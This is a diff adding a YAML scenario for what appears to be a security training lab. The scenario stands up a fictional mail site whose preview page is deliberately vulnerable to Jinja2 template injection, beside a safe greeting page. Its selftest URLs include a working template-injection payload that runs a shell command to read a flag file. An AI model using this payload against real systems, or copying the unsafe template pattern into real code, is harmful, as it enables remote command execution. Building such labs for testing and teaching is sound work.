@@ -1,0 +1,34 @@
+# yaml-language-server: $schema=https://cyphernova1337.github.io/Touchstone/schema/scenario-1.json
+format: 1
+
+id: ssti/jinja2
+track: ssti
+title: "A preview page that builds its template from the input."
+description: >
+  The control case: a newsletter preview pastes the recipient's name into
+  a Jinja2 template before rendering it, and shows template errors. Next to
+  it the greeting page passes the name in as a variable, the way it
+  should be done.
+seed: 30101
+world:
+  site: {name: Lumen Mail}
+  zones:
+    - name: mail.test
+      records:
+        - {name: mail, type: A, value: "@mail"}
+  resolvers:
+    - {name: honest, ip: 10.77.0.2}
+  hosts:
+    - name: mail
+      ip: 10.77.0.20
+      role: ssti
+      hostname: mail.mail.test
+      endpoints:
+        - {path: "/preview", param: "name", value: "Ava", engine: "jinja2", template: "<p>Hello {}, here's what's new this week.</p>", errors: "verbose"}
+        - {path: "/greeting", param: "name", value: "Ava", engine: "jinja2", template: "<p>Hello {}, welcome aboard.</p>", errors: "verbose", safe: true}
+input:
+  domain: mail.test
+selftest:
+  - {url: "http://mail.mail.test/preview?name=%7B%7B7*7%7D%7D", via: "mail", contains: "Hello 49,"}
+  - {url: "http://mail.mail.test/preview?name=%7B%7Bcycler.__init__.__globals__.os.popen('cat%20/app/secret/flag').read()%7D%7D", via: "mail", contains: "TS{"}
+  - {url: "http://mail.mail.test/greeting?name=%7B%7B7*7%7D%7D", via: "mail", contains: "Hello {{7*7}},"}
